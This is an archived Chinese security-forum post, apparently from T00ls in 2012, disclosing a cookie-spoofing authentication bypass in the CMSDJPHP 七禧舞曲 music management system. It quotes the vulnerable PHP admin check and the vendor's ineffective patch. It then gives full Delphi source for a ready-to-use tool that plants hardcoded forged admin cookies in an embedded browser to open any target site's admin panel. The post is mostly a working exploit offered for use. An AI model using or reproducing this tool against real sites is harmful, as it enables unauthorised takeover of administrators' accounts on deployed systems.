@@ -1,0 +1,316 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>CMSDJPHP 七禧舞曲管理系统cookies欺骗漏洞 0day</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>CMSDJPHP 七禧舞曲管理系统cookies欺骗漏洞 0day</h1>
+
+<div class="meta">
+
+作者：charlie
+
+<br>
+
+发布时间：2012-12-23 21:36:09
+
+<br>
+
+浏览：4121
+
+&nbsp;&nbsp;
+
+评论：19
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">CMSDJPHP 七禧舞曲管理系统cookies欺骗漏洞 0day</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-23 21:36:09</span>
+<span class="meta_comments"><a href="articles-21279.html#comments">19</a></span>
+                        <span class="meta_author"><a href="members-profile-5907.html" title="charlie" rel="author" class="article-meta-data"><i class="fa fa-user"></i>charlie</a></span>
+                        <span class="meta_eyes">4121</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">应该是通杀所有PHP版本 。最新版本没有测试。从补丁来看，漏洞依然存在。<br>
+这是一个神级漏洞，体现了程序员的神逻辑。<br>
+看代码<br>
+admin/admin_check.php<div id="code0"><pre><code class="php">&lt;?php<br>
+<br>
+$CD_Version='V1.0';<br>
+$CD_Build='20100501';<br>
+function admincheck($CD_Permission){<br>
+if($_COOKIE['CD_Permission']&lt;&gt;''){<br>
+$menuarr=explode(',',$_COOKIE['CD_Permission']);<br>
+$adminlogined='False';<br>
+for($i=0;$i&lt;count($menuarr);$i++){<br>
+if($menuarr[$i]==$CD_Permission){$adminlogined='True';}<br>
+}<br>
+if($adminlogined=='False'){AdminAlert('出错了，您没有进入本页面的权限！','',2);}<br>
+}else{<br>
+AdminAlert('出错了，您没有进入本页面的权限！','',2);<br>
+}<br>
+}<br>
+if(empty($_COOKIE['CD_AdminID'])){<br>
+AdminAlert('您没有进入本页面的权限，本次操作已被记录！','admin_login.php',0);<br>
+}elseif($_COOKIE['CD_Login']!=md5($_COOKIE['CD_AdminID'].$_COOKIE['CD_AdminUserName'].$_COOKIE['CD_AdminPassWord'].$_COOKIE['CD_Permission'])){//亮点在这句<br>
+AdminAlert('您没有进入本页面的权限，本次操作已被记录！','admin_login.php',0);<br>
+}</code></pre></div>刚刚看的官网最新补丁，注释了两条无关的代码而已：<div id="code1"><pre><code class="php">$CD_Version="V1.1";<br>
+$CD_Build="20121208";<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //if(!eregi($_SERVER['SERVER_NAME'],$_SERVER['HTTP_REFERER'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //&nbsp; &nbsp; &nbsp; &nbsp; echo "&lt;br&gt;&lt;p align=center&gt;&lt;font color='red' style='font-size:9pt'&gt;对不起，为了系统安全，不允许直接输入地址访问本系统的后台管理页面。&lt;/font&gt;&lt;/p&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //&nbsp; &nbsp; &nbsp; &nbsp; exit();&nbsp; &nbsp;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; //}<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function admincheck($CD_Permission){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($_COOKIE['CD_Permission']&lt;&gt;""){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $menuarr=explode(",",$_COOKIE['CD_Permission']);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $adminlogined="False";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; for($i=0;$i&lt;count($menuarr);$i++){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($menuarr[$i]==$CD_Permission){$adminlogined="True";}<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //if($adminlogined=="False"){AdminAlert("出错了，您没有进入本页面的权限！","",2);}<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //AdminAlert("出错了，您没有进入本页面的权限！","",2);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(empty($_COOKIE['CD_AdminID'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; AdminAlert("您没有进入本页面的权限，本次操作已被记录！","admin_login.php",0);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }elseif($_COOKIE['CD_Login']!=md5($_COOKIE['CD_AdminID'].$_COOKIE['CD_AdminUserName'].$_COOKIE['CD_AdminPassWord'].$_COOKIE['CD_Permission'])){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; AdminAlert("您没有进入本页面的权限，本次操作已被记录！","admin_login.php",0);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }</code></pre></div>利用，自己构造一个能让它计算正确的cookies，实在不知道安装一个系统。然后登陆一次。提取自己的cookies。使用delphi 画个webbrowser控件，设置下cookies，傻瓜化工具就诞生了。<div id="code2"><pre><code class="delphi">unit uMain;<br>
+{<br>
+&nbsp; &nbsp;T00ls首发<br>
+}<br>
+<br>
+interface<br>
+<br>
+uses<br>
+&nbsp;&nbsp;Windows, Messages, SysUtils, Variants, Classes, Graphics, Controls, Forms,<br>
+&nbsp;&nbsp;Dialogs, bsSkinData, BusinessSkinForm, bsSkinCtrls, OleCtrls, SHDocVw,<br>
+&nbsp;&nbsp;StdCtrls, Mask, bsSkinBoxCtrls,MSHTML;<br>
+<br>
+type<br>
+&nbsp;&nbsp;TfrmMyFish = class(TForm)<br>
+&nbsp; &nbsp; bsBusinessSkinForm1: TbsBusinessSkinForm;<br>
+&nbsp; &nbsp; bsCompressedStoredSkin1: TbsCompressedStoredSkin;<br>
+&nbsp; &nbsp; bsSkinData1: TbsSkinData;<br>
+&nbsp; &nbsp; pnlContorl: TbsSkinPanel;<br>
+&nbsp; &nbsp; pnlBrowser: TbsSkinPanel;<br>
+&nbsp; &nbsp; wbAdmin: TWebBrowser;<br>
+&nbsp; &nbsp; lblURL: TbsSkinStdLabel;<br>
+&nbsp; &nbsp; edtURL: TbsSkinEdit;<br>
+&nbsp; &nbsp; btnGo: TbsSkinSpeedButton;<br>
+&nbsp; &nbsp; lblFishAdmin: TbsSkinStdLabel;<br>
+&nbsp; &nbsp; edtFishAdmin: TbsSkinEdit;<br>
+&nbsp; &nbsp; pnlLoading: TbsSkinPanel;<br>
+&nbsp; &nbsp; GaugeLoading: TbsSkinGauge;<br>
+&nbsp; &nbsp; lblLoading: TbsSkinStdLabel;<br>
+&nbsp; &nbsp; procedure btnGoClick(Sender: TObject);<br>
+&nbsp; &nbsp; procedure FormResize(Sender: TObject);<br>
+&nbsp; &nbsp; procedure FormCreate(Sender: TObject);<br>
+&nbsp; &nbsp; procedure wbAdminProgressChange(Sender: TObject; Progress,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;ProgressMax: Integer);<br>
+&nbsp;&nbsp;private<br>
+&nbsp; &nbsp; { Private declarations }<br>
+&nbsp;&nbsp;public<br>
+&nbsp; &nbsp; { Public declarations }<br>
+&nbsp;&nbsp;end;<br>
+<br>
+const<br>
+&nbsp;&nbsp;COOKIE_HEAD = 'CD_Login=1df476c11ce215ad5a402afe5f370148; ';<br>
+&nbsp;&nbsp;COOKIE_PASS = 'CD_AdminID=1; CD_AdminUserName=admin; CD_AdminPassWord=7622f895d131b0155232085e7b4a7654; CD_Permission=1%2C2%2C3%2C4%2C5%2C6%2C7%2C8%2C9%2C10%2C11; ';<br>
+var<br>
+&nbsp;&nbsp;frmMyFish: TfrmMyFish;<br>
+&nbsp;&nbsp;Doc: IHTMLDocument2;<br>
+&nbsp;&nbsp;IsTrue: Boolean;<br>
+&nbsp;&nbsp;iP: Integer;<br>
+<br>
+implementation<br>
+<br>
+{$R *.dfm}<br>
+<br>
+function EncDecCode(Text:String; XorPass: Integer): String;<br>
+var<br>
+&nbsp;&nbsp;i, Len: integer;<br>
+begin<br>
+&nbsp;&nbsp;Result:='';<br>
+&nbsp;&nbsp;Len := StrLen(Pchar(Text));<br>
+&nbsp;&nbsp;for i := 1 to Len do<br>
+&nbsp;&nbsp;begin<br>
+&nbsp; &nbsp; Result := Result + Chr(Ord(Text[i]) xor XorPass);<br>
+&nbsp;&nbsp;end;<br>
+end;<br>
+<br>
+function XCode(Str:String):String;<br>
+begin<br>
+&nbsp;&nbsp;Result:='';<br>
+&nbsp;&nbsp;Result:=PChar(EncDecCode(Str,12));<br>
+end;<br>
+<br>
+procedure TfrmMyFish.btnGoClick(Sender: TObject);<br>
+var<br>
+&nbsp;&nbsp;sCookies: string;<br>
+&nbsp;&nbsp;sList: TStrings;<br>
+&nbsp;&nbsp;i: Integer;<br>
+begin<br>
+&nbsp;&nbsp;sCookies := COOKIE_HEAD + COOKIE_PASS;<br>
+&nbsp;&nbsp;lblLoading.Caption := '正在努力···';<br>
+&nbsp;&nbsp;pnlBrowser.Visible := False;<br>
+&nbsp;&nbsp;pnlLoading.Visible := True;<br>
+&nbsp;&nbsp;wbAdmin.Navigate(edtURL.Text);<br>
+&nbsp;&nbsp;repeat<br>
+&nbsp; &nbsp; Application.ProcessMessages;<br>
+&nbsp; &nbsp; Sleep(50);<br>
+&nbsp;&nbsp;until not wbAdmin.Busy;<br>
+&nbsp;&nbsp;Doc := wbadmin.Document as IHTMLDocument2;<br>
+&nbsp;&nbsp;sList := TStringList.Create;<br>
+&nbsp;&nbsp;try<br>
+&nbsp; &nbsp; sList.CommaText := sCookies;<br>
+&nbsp; &nbsp; for i:=0 to sList.Count-1 do<br>
+&nbsp; &nbsp; begin<br>
+&nbsp; &nbsp;&nbsp; &nbsp;Doc.cookie := sList.Strings[i];<br>
+&nbsp; &nbsp; end;<br>
+&nbsp; &nbsp; pnlBrowser.Visible := True;<br>
+&nbsp; &nbsp; pnlLoading.Visible := False;<br>
+&nbsp; &nbsp; wbAdmin.Refresh;<br>
+&nbsp;&nbsp;finally<br>
+&nbsp; &nbsp; sList.Free;<br>
+&nbsp;&nbsp;end;<br>
+end;<br>
+<br>
+procedure TfrmMyFish.FormResize(Sender: TObject);<br>
+begin<br>
+&nbsp;&nbsp;edtURL.Width := pnlContorl.Width - 150 - 100;<br>
+&nbsp;&nbsp;btnGo.Left := pnlContorl.Width - 75;<br>
+&nbsp;&nbsp;GaugeLoading.Width := pnlLoading.Width div 100 * 70;<br>
+&nbsp;&nbsp;GaugeLoading.Left := (pnlLoading.Width - GaugeLoading.Width) div 2;<br>
+&nbsp;&nbsp;GaugeLoading.Top&nbsp;&nbsp;:= pnlLoading.Height div 2 - 100;<br>
+&nbsp;&nbsp;lblLoading.Width := pnlLoading.Width div 100 * 70;<br>
+&nbsp;&nbsp;lblLoading.Left :=&nbsp;&nbsp;(pnlLoading.Width - GaugeLoading.Width) div 2;<br>
+&nbsp;&nbsp;lblLoading.Top :=&nbsp;&nbsp;pnlLoading.Height div 2 + 50;<br>
+end;<br>
+<br>
+procedure TfrmMyFish.FormCreate(Sender: TObject);<br>
+begin<br>
+&nbsp;&nbsp;pnlBrowser.Visible := False;<br>
+&nbsp;&nbsp;pnlBrowser.Align := alClient;<br>
+&nbsp;&nbsp;wbAdmin.Align&nbsp; &nbsp; := alClient;<br>
+&nbsp;&nbsp;pnlLoading.Visible := True;<br>
+&nbsp;&nbsp;pnlLoading.Align := alClient;<br>
+&nbsp;&nbsp;GaugeLoading.Value := 0;<br>
+&nbsp;&nbsp;lblLoading.Caption := '初始化完毕。';<br>
+end;<br>
+<br>
+procedure TfrmMyFish.wbAdminProgressChange(Sender: TObject; Progress,<br>
+&nbsp;&nbsp;ProgressMax: Integer);<br>
+begin<br>
+&nbsp;&nbsp;if ProgressMax&lt;&gt;0 then<br>
+&nbsp;&nbsp;begin<br>
+&nbsp; &nbsp; iP:=Progress*100 div ProgressMax;<br>
+&nbsp; &nbsp; GaugeLoading.Value := iP;<br>
+&nbsp;&nbsp;end else;<br>
+end;<br>
+<br>
+end.</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/07_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5907.html"><span>charlie</span></a><span class="posts">8篇文章</span><span class="posts">134篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
